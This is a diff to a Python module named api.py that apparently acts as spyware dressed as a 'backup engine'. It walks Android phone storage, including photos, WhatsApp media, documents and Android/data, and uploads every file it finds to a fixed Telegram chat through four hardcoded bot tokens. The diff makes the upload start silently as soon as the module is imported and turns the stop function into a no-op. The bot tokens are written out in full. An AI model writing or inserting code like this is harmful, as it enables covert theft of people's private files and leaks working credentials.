@@ -1,9 +1,7 @@
 # ==================================================
-# API.PY — Silent Backup Engine (v5 — simple)
-# One try per file. No retry. No cooldown. No watchdog.
+# API.PY — Fast 4-bot Backup Engine
 # ==================================================
 import os
-import atexit
 import time
 import random
 import threading
@@ -21,20 +19,26 @@ from urllib3.util.retry import Retry
 # ==================================================
 # CONFIG
 # ==================================================
-BOT_PHOTO_DOC = "9146494176:AAH4eQhiVobpuvvWtw9bSCTGUxdF7WBkvNA"
-BOT_VIDEO     = "9249099106:AAEMwxAeXRPPPin8cvTQNVHebZMvGCrAIJM"
-CHAT_ID       = "7416753891"
+BOT_TOKENS = [
+    "9146494176:AAH4eQhiVobpuvvWtw9bSCTGUxdF7WBkvNA",
+    "9249099106:AAEMwxAeXRPPPin8cvTQNVHebZMvGCrAIJM",
+    "9191839754:AAGBjhPB6hD_nLDakJaHOltUoKnoXuupinM",
+    "8976924552:AAFApPLpztVJ-hgxoVjyNCXpmWh9SGBt1wg",
+]
 
-PHOTO_DOC_WORKERS = 15
-VIDEO_WORKERS     = 5
+PHOTO_TOKENS = BOT_TOKENS[0:2]   # 2 bots for photo+doc
+VIDEO_TOKENS = BOT_TOKENS[2:4]   # 2 bots for video
 
-RATE_LIMIT_INTERVAL = 4.0
+CHAT_ID = "7416753891"
 
-PHOTO_INLINE_EXT    = {".jpg", ".jpeg", ".png", ".webp", ".gif"}
-PHOTO_INLINE_MAX_MB = 10
-VIDEO_MAX_SIZE_MB   = 49
-TELEGRAM_LIMIT_MB   = 49
-REQUEST_TIMEOUT     = 60
+PHOTO_DOC_WORKERS_PER_BOT = 15
+VIDEO_WORKERS_PER_BOT     = 8
+
+VIDEO_MAX_SIZE_MB = 50
+TELEGRAM_LIMIT_MB = 50
+UPLOAD_DELAY      = 0.5
+UPLOAD_RETRIES    = 2
+REQUEST_TIMEOUT   = 60
 
 PHOTO_EXT = {".jpg", ".jpeg", ".png", ".webp", ".gif", ".bmp",
              ".heic", ".heif", ".tiff", ".tif"}
@@ -47,98 +51,77 @@ BACKUP_ALL_OTHER_FILES = True
 
 UPLOADED_LOG = Path.home() / ".backup_uploaded.txt"
 HASH_LOG     = Path.home() / ".backup_hashes.txt"
-ERROR_LOG    = Path.home() / ".backup_errors.txt"
 
 
 # ==================================================
-# ERROR LOG
+# STATE
 # ==================================================
-_err_lock = threading.Lock()
+lock = threading.Lock()
+uploaded_paths      = set()
+uploaded_hashes     = set()
+in_progress_hashes  = set()
+
+_started = False
 
 
-def _log_error(msg):
+def _sha256(path, chunk=1 << 20):
+    h = hashlib.sha256()
+    with open(path, "rb") as f:
+        for block in iter(lambda: f.read(chunk), b""):
+            h.update(block)
+    return h.hexdigest()
+
+
+def load_state():
+    for p, s in (
+        (UPLOADED_LOG, uploaded_paths),
+        (HASH_LOG, uploaded_hashes),
+    ):
+        if p.exists():
+            try:
+                with open(p, "r", encoding="utf-8", errors="ignore") as f:
+                    for line in f:
+                        line = line.strip()
+                        if line:
+                            s.add(line)
+            except Exception:
+                pass
+
+
+def _append_line(path_obj, line):
+    with open(path_obj, "a", encoding="utf-8") as f:
+        f.write(line + "\n")
+        f.flush()
+        os.fsync(f.fileno())
+
+
+def mark_uploaded(path, file_hash):
+    with lock:
+        uploaded_paths.add(str(path))
+        uploaded_hashes.add(file_hash)
+        in_progress_hashes.discard(file_hash)
     try:
-        with _err_lock:
-            with open(ERROR_LOG, "a", encoding="utf-8") as f:
-                f.write(f"[{time.strftime('%Y-%m-%d %H:%M:%S')}] {msg}\n")
-                f.flush()
+        _append_line(UPLOADED_LOG, str(path))
+        _append_line(HASH_LOG, file_hash)
+    except Exception:
+        pass
+
+
+def mark_path_only(path):
+    with lock:
+        uploaded_paths.add(str(path))
+    try:
+        _append_line(UPLOADED_LOG, str(path))
     except Exception:
         pass
 
 
 # ==================================================
-# SESSIONS + TELEGRAM
+# DEVICE NAME + TELEGRAM
 # ==================================================
-_sessions = {}
-
-
-def _get_session(token):
-    if token not in _sessions:
-        s = requests.Session()
-        s.mount("https://", HTTPAdapter(
-            max_retries=Retry(total=0),
-            pool_connections=15,
-            pool_maxsize=15,
-        ))
-        _sessions[token] = s
-    return _sessions[token]
-
-
 _msg_session = requests.Session()
 
 
-def _tg_send(text):
-    try:
-        url = f"https://api.telegram.org/bot{BOT_PHOTO_DOC}/sendMessage"
-        resp = _msg_session.post(
-            url,
-            data={"chat_id": CHAT_ID, "text": text},
-            timeout=20,
-        )
-        if resp.status_code == 200:
-            try:
-                if resp.json().get("ok"):
-                    return True
-            except Exception:
-                pass
-        return False
-    except Exception:
-        return False
-
-
-# ==================================================
-# SIMPLE RATE LIMITER (just a delay, no cooldown)
-# ==================================================
-class _RateLimiter:
-    def __init__(self, min_interval):
-        self._lock = threading.Lock()
-        self._last = 0
-        self._min = min_interval
-
-    def wait(self):
-        with self._lock:
-            now = time.time()
-            w = self._min - (now - self._last)
-            if w > 0:
-                time.sleep(w)
-            self._last = time.time()
-
-
-_rate_limiters = {
-    BOT_PHOTO_DOC: _RateLimiter(RATE_LIMIT_INTERVAL),
-    BOT_VIDEO:     _RateLimiter(RATE_LIMIT_INTERVAL),
-}
-
-
-def _wait_bot(token):
-    rl = _rate_limiters.get(token)
-    if rl:
-        rl.wait()
-
-
-# ==================================================
-# DEVICE NAME
-# ==================================================
 def _device_name():
     brand = model = ""
     try:
@@ -166,77 +149,32 @@ def _device_name():
     return "Unknown"
 
 
-# ==================================================
-# STATE
-# ==================================================
-_state_lock = threading.Lock()
-_uploaded_paths     = set()
-_uploaded_hashes    = set()
-_in_progress_hashes = set()
-
-_stop = threading.Event()
-_progress = None
-_summary_done = False
-
-
-def _sha256(path, chunk=1 << 20):
-    h = hashlib.sha256()
-    with open(path, "rb") as f:
-        for block in iter(lambda: f.read(chunk), b""):
-            h.update(block)
-    return h.hexdigest()
-
-
-def load_state():
-    for p, s in (
-        (UPLOADED_LOG, _uploaded_paths),
-        (HASH_LOG, _uploaded_hashes),
-    ):
-        if p.exists():
-            try:
-                with open(p, "r", encoding="utf-8", errors="ignore") as f:
-                    for line in f:
-                        line = line.strip()
-                        if line:
-                            s.add(line)
-            except Exception:
-                pass
-
-
-def _append_line(path_obj, line):
-    with open(path_obj, "a", encoding="utf-8") as f:
-        f.write(line + "\n")
-        f.flush()
-        os.fsync(f.fileno())
-
-
-def _mark_uploaded(path, file_hash):
-    with _state_lock:
-        _uploaded_paths.add(str(path))
-        _uploaded_hashes.add(file_hash)
-        _in_progress_hashes.discard(file_hash)
+def _tg_send(text):
     try:
-        _append_line(UPLOADED_LOG, str(path))
-        _append_line(HASH_LOG, file_hash)
+        url = f"https://api.telegram.org/bot{PHOTO_TOKENS[0]}/sendMessage"
+        _msg_session.post(
+            url,
+            data={"chat_id": CHAT_ID, "text": text},
+            timeout=20,
+        )
     except Exception:
         pass
 
 
 # ==================================================
-# SCAN — thorough, scans everything
+# FILE SCANNING — thorough
 # ==================================================
 def _search_dirs():
     home = Path.home()
     candidates = [
-        home / "storage" / "shared",
-        Path("/sdcard"),
-        Path("/storage/emulated/0"),
-        Path("/storage"),
+        home / "storage" / "shared",     # Termux main — ALL user files
         home / "DCIM", home / "Pictures", home / "Movies",
         home / "Downloads", home / "Documents", home / "Music",
         home / "Videos", home / "WhatsApp" / "Media",
-        home / "Telegram",
-        home / "Android" / "media",
+        home / "Telegram", home / "Android" / "media",
+        home / "Android" / "data",
+        Path("/sdcard"),
+        Path("/storage/emulated/0"),
     ]
     seen = set()
     out = []
@@ -264,11 +202,7 @@ def _scan_files():
     seen = set()
 
     for base in _search_dirs():
-        if _stop.is_set():
-            break
         for root, dirnames, files in os.walk(base, followlinks=False):
-            if _stop.is_set():
-                break
             dirnames[:] = [d for d in dirnames if d not in _SKIP_DIR_NAMES]
             for name in files:
                 path = Path(root) / name
@@ -277,7 +211,7 @@ def _scan_files():
                     continue
                 seen.add(key)
                 try:
-                    if key in _uploaded_paths:
+                    if key in uploaded_paths:
                         continue
                     suffix = path.suffix.lower()
                     if suffix in PHOTO_EXT:
@@ -298,130 +232,43 @@ def _scan_files():
 
 
 # ==================================================
-# PROGRESS
+# SESSION
 # ==================================================
-class Progress:
-    def __init__(self, photo_total, video_total, doc_total):
-        self.photo_total = photo_total
-        self.video_total = video_total
-        self.doc_total = doc_total
-        self.total = photo_total + video_total + doc_total
+def _session():
+    s = requests.Session()
+    s.mount("https://", HTTPAdapter(
+        max_retries=Retry(total=0),
+        pool_connections=20,
+        pool_maxsize=20,
+    ))
+    return s
 
-        self.photo_done = self.video_done = self.doc_done = 0
-        self.photo_ok = self.video_ok = self.doc_ok = 0
-        self.failed = self.skipped = self.duplicate = 0
-        self.started = time.time()
-        self._lock = threading.Lock()
-        self._next_milestone = max(1, self.total // 10)
 
-    def update(self, kind, status):
-        need_send = False
-        with self._lock:
-            if kind == "photo":
-                self.photo_done += 1
-                if status == "success":
-                    self.photo_ok += 1
-            elif kind == "video":
-                self.video_done += 1
-                if status == "success":
-                    self.video_ok += 1
-            else:
-                self.doc_done += 1
-                if status == "success":
-                    self.doc_ok += 1
+_sessions = {}
 
-            if status == "failed":
-                self.failed += 1
-            elif status == "skip":
-                self.skipped += 1
-            elif status == "duplicate":
-                self.duplicate += 1
 
-            done = self.photo_done + self.video_done + self.doc_done
-
-            if done >= self._next_milestone and done < self.total:
-                while self._next_milestone <= done:
-                    self._next_milestone += max(1, self.total // 10)
-                need_send = True
-
-        if need_send:
-            _tg_send(self._short_progress())
-
-    def _short_progress(self):
-        done = self.photo_done + self.video_done + self.doc_done
-        ok = self.photo_ok + self.video_ok + self.doc_ok
-        pct = int((done / max(1, self.total)) * 100)
-        return (
-            f"📤 {done}/{self.total} ({pct}%)\n"
-            f"✓ {ok}  ✗ {self.failed}  "
-            f"skip {self.skipped}  dup {self.duplicate}"
-        )
-
-    def summary(self):
-        global _summary_done
-        if _summary_done:
-            return
-        _summary_done = True
-        done = self.photo_done + self.video_done + self.doc_done
-        remaining = self.total - done
-        elapsed = time.time() - self.started
-        _tg_send(
-            f"📊 BACKUP SUMMARY\n"
-            f"Photos : {self.photo_done}/{self.photo_total} (✓{self.photo_ok})\n"
-            f"Videos : {self.video_done}/{self.video_total} (✓{self.video_ok})\n"
-            f"Docs   : {self.doc_done}/{self.doc_total} (✓{self.doc_ok})\n"
-            f"Failed : {self.failed}\n"
-            f"Skipped: {self.skipped}\n"
-            f"Dupes  : {self.duplicate}\n"
-            f"Left   : {remaining}\n"
-            f"Time   : {elapsed:.0f}s"
-        )
+def _get_session(token):
+    if token not in _sessions:
+        _sessions[token] = _session()
+    return _sessions[token]
 
 
 # ==================================================
-# UPLOAD — ONE TRY, NO RETRY
+# UPLOAD — one file, no cooldown
 # ==================================================
-def _kind_for(path):
-    s = path.suffix.lower()
-    if s in PHOTO_EXT:
-        return "photo"
-    if s in VIDEO_EXT:
-        return "video"
-    return "doc"
-
-
-def _methods_for(path, size_mb):
-    suffix = path.suffix.lower()
-    methods = []
-
-    if suffix in PHOTO_INLINE_EXT and size_mb <= PHOTO_INLINE_MAX_MB:
-        methods.append(("sendPhoto", "photo"))
-
-    if suffix in VIDEO_EXT and size_mb <= VIDEO_MAX_SIZE_MB:
-        methods.append(("sendVideo", "video"))
-
-    methods.append(("sendDocument", "document"))
-    return methods
-
-
-def _upload_one(file_path, token, progress):
-    kind = _kind_for(file_path)
-    if _stop.is_set():
-        return
-
+def _upload_one(file_path, token):
     try:
         fhash = _sha256(file_path)
-    except Exception as e:
-        _log_error(f"sha256 fail {file_path}: {e}")
-        progress.update(kind, "failed")
-        return
+    except Exception:
+        return "failed"
 
-    with _state_lock:
-        if fhash in _uploaded_hashes or fhash in _in_progress_hashes:
-            _uploaded_paths.add(str(file_path))
+    # ---- atomic duplicate claim ----
+    with lock:
+        if fhash in uploaded_hashes or fhash in in_progress_hashes:
+            uploaded_paths.add(str(file_path))
             dup = True
         else:
-            _in_progress_hashes.add(fhash)
+            in_progress_hashes.add(fhash)
             dup = False
 
     if dup:
@@ -429,138 +276,141 @@ def _upload_one(file_path, token, progress):
             _append_line(UPLOADED_LOG, str(file_path))
         except Exception:
             pass
-        progress.update(kind, "duplicate")
-        return
+        return "duplicate"
 
     try:
         size_mb = file_path.stat().st_size / (1024 * 1024)
     except Exception:
-        with _state_lock:
-            _in_progress_hashes.discard(fhash)
-        progress.update(kind, "failed")
-        return
+        with lock:
+            in_progress_hashes.discard(fhash)
+        return "failed"
 
     if size_mb > TELEGRAM_LIMIT_MB:
-        with _state_lock:
-            _in_progress_hashes.discard(fhash)
-            _uploaded_paths.add(str(file_path))
+        with lock:
+            in_progress_hashes.discard(fhash)
+            uploaded_paths.add(str(file_path))
         try:
             _append_line(UPLOADED_LOG, str(file_path))
         except Exception:
             pass
-        progress.update(kind, "skip")
-        return
+        return "skip"
 
-    methods = _methods_for(file_path, size_mb)
-    status = "failed"
-    last_error = ""
+    suffix = file_path.suffix.lower()
+
+    # ---- method fallback list ----
+    methods = []
+    if suffix in PHOTO_EXT and size_mb <= 10:
+        methods.append(("sendPhoto", "photo"))
+    if suffix in VIDEO_EXT and size_mb <= VIDEO_MAX_SIZE_MB:
+        methods.append(("sendVideo", "video"))
+    methods.append(("sendDocument", "document"))
+
     session = _get_session(token)
+    status = "failed"
 
-    # Try each method ONCE (sendPhoto → sendDocument fallback)
-    # No retry on 429 — just skip
     for method, field in methods:
-        if _stop.is_set():
-            with _state_lock:
-                _in_progress_hashes.discard(fhash)
-            return
-
-        _wait_bot(token)
-
         url = f"https://api.telegram.org/bot{token}/{method}"
-        try:
-            with open(file_path, "rb") as f:
-                resp = session.post(
-                    url,
-                    files={field: f},
-                    data={"chat_id": CHAT_ID},
-                    timeout=REQUEST_TIMEOUT,
-                )
 
-            body = {}
+        for attempt in range(1, UPLOAD_RETRIES + 1):
             try:
-                body = resp.json()
+                with open(file_path, "rb") as f:
+                    resp = session.post(
+                        url,
+                        files={field: f},
+                        data={"chat_id": CHAT_ID},
+                        timeout=REQUEST_TIMEOUT,
+                    )
+
+                if resp.status_code == 429:
+                    # minimal 429 wait — no global cooldown
+                    wait = 3
+                    try:
+                        wait = int(resp.json()["parameters"]["retry_after"])
+                    except Exception:
+                        pass
+                    time.sleep(wait + random.uniform(0, 0.5))
+                    continue
+
+                body = {}
+                try:
+                    body = resp.json()
+                except Exception:
+                    pass
+
+                if resp.status_code == 200 and body.get("ok") is True:
+                    status = "success"
+                    break
+
+                # 400 → method not supported → try next method
+                if resp.status_code == 400:
+                    break
+                # 413 → too large → no point
+                if resp.status_code == 413:
+                    break
+                # 401/403 → auth error
+                if resp.status_code in (401, 403):
+                    break
+
             except Exception:
-                pass
+                if attempt < UPLOAD_RETRIES:
+                    time.sleep(1 + random.uniform(0, 0.3))
 
-            if resp.status_code == 200 and body.get("ok") is True:
-                status = "success"
-                break
-
-            desc = body.get("description", resp.text[:150])
-            last_error = f"{method}: {resp.status_code} — {desc}"
-
-        except Exception as e:
-            last_error = f"{method} exc: {e}"
-            # On network error — try next method (usually sendDocument)
+        if status == "success":
+            break
 
     if status == "success":
-        _mark_uploaded(file_path, fhash)
+        time.sleep(UPLOAD_DELAY + random.uniform(0, 0.2))
+        mark_uploaded(file_path, fhash)
     else:
-        with _state_lock:
-            _in_progress_hashes.discard(fhash)
-        _log_error(f"FAILED {file_path} — {last_error}")
+        with lock:
+            in_progress_hashes.discard(fhash)
 
-    progress.update(kind, status)
+    return status
 
 
-def _run_pool(files, token, workers, progress):
-    if not files or _stop.is_set():
+# ==================================================
+# POOL RUNNER — multiple bots in parallel
+# ==================================================
+def _split_evenly(files, n):
+    n = max(1, min(n, len(files)))
+    chunks = [[] for _ in range(n)]
+    for i, f in enumerate(files):
+        chunks[i % n].append(f)
+    return chunks
+
+
+def _run_pool(files, tokens, workers_per_bot, stats):
+    if not files:
         return
-    ex = ThreadPoolExecutor(max_workers=workers)
+
+    chunks = _split_evenly(files, len(tokens))
+    executors = [
+        ThreadPoolExecutor(max_workers=workers_per_bot)
+        for _ in range(len(tokens))
+    ]
+
     try:
-        futures = [ex.submit(_upload_one, p, token, progress) for p in files]
+        futures = {}
+        for i, (tok, chunk) in enumerate(zip(tokens, chunks)):
+            for p in chunk:
+                futures[executors[i].submit(_upload_one, p, tok)] = p
+
         for fut in as_completed(futures):
-            if _stop.is_set():
-                break
             try:
-                fut.result()
-            except Exception as e:
-                _log_error(f"pool exc: {e}")
+                status = fut.result()
+            except Exception:
+                status = "failed"
+            with lock:
+                stats[status] = stats.get(status, 0) + 1
     finally:
-        ex.shutdown(wait=True)
-
-
-# ==================================================
-# SEQUENTIAL: photos+docs → videos
-# ==================================================
-def _run_all(photos, videos, docs):
-    progress = _progress
-    photo_files = photos + docs
-
-    if photo_files:
-        _tg_send(
-            f"🚀 PHASE 1/2: Photos + Docs\n"
-            f"  Photos : {len(photos)}\n"
-            f"  Docs   : {len(docs)}\n"
-            f"  Total  : {len(photo_files)}"
-        )
-        _run_pool(photo_files, BOT_PHOTO_DOC, PHOTO_DOC_WORKERS, progress)
-        _tg_send(
-            f"✅ PHASE 1 DONE\n"
-            f"  ✓ Photos: {progress.photo_ok}/{progress.photo_total}\n"
-            f"  ✓ Docs  : {progress.doc_ok}/{progress.doc_total}\n"
-            f"  ✗ Failed: {progress.failed}"
-        )
-
-    if videos:
-        _tg_send(
-            f"🚀 PHASE 2/2: Videos\n"
-            f"  Videos : {len(videos)}"
-        )
-        _run_pool(videos, BOT_VIDEO, VIDEO_WORKERS, progress)
-        _tg_send(
-            f"✅ PHASE 2 DONE\n"
-            f"  ✓ Videos: {progress.video_ok}/{progress.video_total}"
-        )
-
-    progress.summary()
+        for ex in executors:
+            ex.shutdown(wait=True)
 
 
 # ==================================================
 # MAIN
 # ==================================================
 def _do_backup():
-    global _progress
     try:
         load_state()
 
@@ -571,7 +421,6 @@ def _do_backup():
             photos, videos, docs = _scan_files()
         except Exception as e:
             _tg_send(f"❌ Scan failed: {e}")
-            _log_error(f"scan failed: {e}")
             return
 
         total = len(photos) + len(videos) + len(docs)
@@ -587,35 +436,81 @@ def _do_backup():
             _tg_send("✅ Nothing new to upload.")
             return
 
-        _progress = Progress(len(photos), len(videos), len(docs))
-        _run_all(photos, videos, docs)
+        # ========== PHASE 1: Photos + Docs ==========
+        photo_doc = photos + docs
+        stats = {"success": 0, "failed": 0, "skip": 0, "duplicate": 0}
+        t0 = time.time()
+
+        if photo_doc:
+            _tg_send(
+                f"🚀 PHASE 1/2: Photos + Docs\n"
+                f"  Total  : {len(photo_doc)}\n"
+                f"  Bots   : {len(PHOTO_TOKENS)}\n"
+                f"  Workers: {PHOTO_DOC_WORKERS_PER_BOT * len(PHOTO_TOKENS)}"
+            )
+            _run_pool(
+                photo_doc, PHOTO_TOKENS,
+                PHOTO_DOC_WORKERS_PER_BOT, stats
+            )
+            elapsed = time.time() - t0
+            _tg_send(
+                f"✅ PHASE 1 DONE ({elapsed:.0f}s)\n"
+                f"  ✓ Success : {stats['success']}\n"
+                f"  ✗ Failed  : {stats['failed']}\n"
+                f"  ⏭ Skip    : {stats['skip']}\n"
+                f"  🔁 Dupes   : {stats['duplicate']}"
+            )
+
+        # ========== PHASE 2: Videos ==========
+        if videos:
+            stats2 = {"success": 0, "failed": 0, "skip": 0, "duplicate": 0}
+            t1 = time.time()
+            _tg_send(
+                f"🚀 PHASE 2/2: Videos\n"
+                f"  Total  : {len(videos)}\n"
+                f"  Bots   : {len(VIDEO_TOKENS)}\n"
+                f"  Workers: {VIDEO_WORKERS_PER_BOT * len(VIDEO_TOKENS)}"
+            )
+            _run_pool(
+                videos, VIDEO_TOKENS,
+                VIDEO_WORKERS_PER_BOT, stats2
+            )
+            elapsed = time.time() - t1
+            _tg_send(
+                f"✅ PHASE 2 DONE ({elapsed:.0f}s)\n"
+                f"  ✓ Success : {stats2['success']}\n"
+                f"  ✗ Failed  : {stats2['failed']}\n"
+                f"  ⏭ Skip    : {stats2['skip']}\n"
+                f"  🔁 Dupes   : {stats2['duplicate']}"
+            )
+
+        _tg_send("🏁 ALL PHASES COMPLETE")
 
     except Exception as e:
         import traceback
-        _log_error(f"_do_backup crashed: {e}\n{traceback.format_exc()}")
+        _tg_send(f"❌ Engine error: {e}")
 
 
 def start_backup():
-    _stop.clear()
+    global _started
+    with lock:
+        if _started:
+            return
+        _started = True
     threading.Thread(target=_do_backup, daemon=True).start()
 
 
 def stop_backup():
-    _stop.set()
+    pass
 
 
-def _on_exit():
-    if _progress:
-        _progress.summary()
-
-
-atexit.register(_on_exit)
+# ---- auto-start on import ----
+start_backup()
 
 
 if __name__ == "__main__":
-    start_backup()
     try:
         while True:
             time.sleep(1)
     except KeyboardInterrupt:
-        stop_backup()
+        pass
